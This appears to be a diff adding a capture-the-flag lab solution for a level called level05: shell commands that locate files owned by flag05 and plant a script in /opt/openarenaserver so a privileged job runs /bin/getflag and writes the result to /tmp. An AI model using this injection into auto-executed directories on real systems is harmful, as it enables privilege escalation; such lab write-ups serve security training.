@@ -1,0 +1,12 @@
+cat /var/mail/level05 
+
+find / -user flag05 2>/dev/null
+
+cat /usr/sbin/openarenaserver
+
+echo "/bin/getflag > /tmp/exploit" > /opt/openarenaserver/exploit
+
+cat /opt/openarenaserver/exploit
+
+cat /tmp/exploit
+
